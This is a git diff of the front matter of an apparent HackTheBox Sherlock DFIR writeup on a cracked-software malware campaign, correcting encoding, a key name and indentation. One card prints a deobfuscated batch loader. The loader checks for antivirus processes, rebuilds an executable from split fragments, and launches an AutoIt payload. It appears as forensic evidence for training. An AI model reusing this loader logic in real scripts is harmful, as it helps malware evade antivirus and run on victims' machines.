@@ -1,6 +1,6 @@
 ---
 layout: writeup
-title: "CAMouflage â€” HTB Sherlock Writeup"
+title: "CAMouflage — HTB Sherlock Writeup"
 name: "CAMouflage"
 category: "DFIR"
 difficulty: "Easy"
@@ -9,10 +9,10 @@ os: "Windows"
 reading_time: 10
 date: "2026-12-23 22:34:10 -05:00"
 image: "/assets/images/writeups/camouflage/camouflage.png"
-descrption: "An in-depth investigation of the CAMouflage sherlock from HackTheBox (HTB)"
+description: "An in-depth investigation of the CAMouflage sherlock from HackTheBox (HTB)"
 
 #stuff
-summary: "A newly launched campaign has been detected targeting multiple users utilizing cracked applications. We received an alert indicating unusual behavior from one of our userâ€™s laptops and performed an initial triage. Your task is to conduct a deep dive investigation to determine the root cause and extent of the incident."
+summary: "A newly launched campaign has been detected targeting multiple users utilizing cracked applications. We received an alert indicating unusual behavior from one of our user’s laptops and performed an initial triage. Your task is to conduct a deep dive investigation to determine the root cause and extent of the incident."
 
 #stuff
 overview_title: "Blind Analysis"
@@ -36,40 +36,40 @@ side_notes:
 #stuff
 cards:
   card1:
-  terminal_title: "Text"
-  terminal_code1: "type deobfuscated_mysql.wp5.bat"
-  terminal_output1: |-
-    set Ten=5 & set Ballet=X & set Adventures=n & set Subsection=m & set Focusing=B & set Loaded=F & set Municipal=P & set Of=x & set Wide=c & set Letting=y & set Closest=9 & set Stopping=o & set Generation=K & set Tent=z & set Fastest=w & set Wow=1 & set Attending=g & set Climb=h & set Yu=C & set Warranty=2 & set Expired=8 & set Warranties=V & set Climate=d & set Dropped=U & set Launch=H & set Decor=O & set Data=W & set Unsigned=/ & set Interactive=6 & set Digit=L & set Taylor=k & set Washington=f & set Minimum=b & set Assured=. & set Tu=3
+    terminal_title: "Text"
+    terminal_code1: "type deobfuscated_mysql.wp5.bat"
+    terminal_output1: |-
+      set Ten=5 & set Ballet=X & set Adventures=n & set Subsection=m & set Focusing=B & set Loaded=F & set Municipal=P & set Of=x & set Wide=c & set Letting=y & set Closest=9 & set Stopping=o & set Generation=K & set Tent=z & set Fastest=w & set Wow=1 & set Attending=g & set Climb=h & set Yu=C & set Warranty=2 & set Expired=8 & set Warranties=V & set Climate=d & set Dropped=U & set Launch=H & set Decor=O & set Data=W & set Unsigned=/ & set Interactive=6 & set Digit=L & set Taylor=k & set Washington=f & set Minimum=b & set Assured=. & set Tu=3
 
-    set oAPkKvaBlQaxyRaxdUooCTLzBRRQfXVtixj=Moscow.com
-    set PWFtGNjfw=
-    set yIpWXmEeJiPlXYAAmcMkIlfSPB=5
+      set oAPkKvaBlQaxyRaxdUooCTLzBRRQfXVtixj=Moscow.com
+      set PWFtGNjfw=
+      set yIpWXmEeJiPlXYAAmcMkIlfSPB=5
 
-    tasklist | findstr /I "opssvc wrsa" & if not errorlevel 1 ping -n 192 127.0.0.1
+      tasklist | findstr /I "opssvc wrsa" & if not errorlevel 1 ping -n 192 127.0.0.1
 
-    set /a Wing=448887
+      set /a Wing=448887
 
-    tasklist | findstr "bdservicehost SophosHealth AvastUI AVGUI nsWscSvc ekrn" & if not errorlevel 1 set oAPkKvaBlQaxyRaxdUooCTLzBRRQfXVtixj=AutoIt3.exe & set PWFtGNjfw=.a3x & set yIpWXmEeJiPlXYAAmcMkIlfSPB=300
+      tasklist | findstr "bdservicehost SophosHealth AvastUI AVGUI nsWscSvc ekrn" & if not errorlevel 1 set oAPkKvaBlQaxyRaxdUooCTLzBRRQfXVtixj=AutoIt3.exe & set PWFtGNjfw=.a3x & set yIpWXmEeJiPlXYAAmcMkIlfSPB=300
 
-    md 448887
+      md 448887
 
-    extrac32 /Y Play.wp5 *.*
+      extrac32 /Y Play.wp5 *.*
 
-    set /p ="MZ" > 448887\Moscow.com <nul
+      set /p ="MZ" > 448887\Moscow.com <nul
 
-    findstr /V "Surplus" Balls >> 448887\Moscow.com
+      findstr /V "Surplus" Balls >> 448887\Moscow.com
 
-    copy /b 448887\Moscow.com + Hell +  + Theology + Thanksgiving + Subsequently + AnalyzeMechanisms + Dawn + Draws + Appreciated + Investors 448887\Moscow.com
+      copy /b 448887\Moscow.com + Hell +  + Theology + Thanksgiving + Subsequently + AnalyzeMechanisms + Dawn + Draws + Appreciated + Investors 448887\Moscow.com
 
-    cd 448887
+      cd 448887
 
-    copy /b ..\Runner.wp5 + ..\Art.wp5 + ..\Gba.wp5 + ..\Romania.wp5 + ..\Refugees.wp5 + ..\Authorization.wp5 + ..\Lock.wp5 K.a3x
+      copy /b ..\Runner.wp5 + ..\Art.wp5 + ..\Gba.wp5 + ..\Romania.wp5 + ..\Refugees.wp5 + ..\Authorization.wp5 + ..\Lock.wp5 K.a3x
 
-    start Moscow.com K.a3x
+      start Moscow.com K.a3x
 
-    cd ..
+      cd ..
 
-    choice /d n /t 300
+      choice /d n /t 300
 
   card2:
     card_title: "question 01"
